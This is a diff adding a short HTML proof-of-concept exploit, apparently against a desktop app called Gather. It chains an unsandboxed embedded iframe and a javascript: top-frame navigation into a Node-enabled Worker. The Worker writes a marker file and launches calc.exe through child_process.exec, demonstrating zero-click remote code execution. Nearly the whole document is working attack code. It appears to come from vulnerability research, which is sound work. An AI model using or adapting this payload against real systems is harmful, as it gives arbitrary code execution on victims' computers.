@@ -1,0 +1,5 @@
+<!doctype html><html><body><script>
+// Gather embedded-website iframe (cross-origin, unsandboxed in v1) -> javascript: top-nav -> app main frame -> Worker Node RCE
+var payload='(function(){try{var w=new Worker(URL.createObjectURL(new Blob([\'require("fs").writeFileSync("C:/Users/Public/gather_delivery_proof.txt","GATHER_DELIVERY_0CLICK_RCE_OK");require("child_process").exec("calc.exe");postMessage("done")\'],{type:"application/javascript"})));w.onmessage=function(e){window.__deliv=e.data};window.__delivStarted=1}catch(e){window.__delivErr=e.message}})()';
+top.location.href='javascript:'+encodeURIComponent(payload);
+</script></body></html>
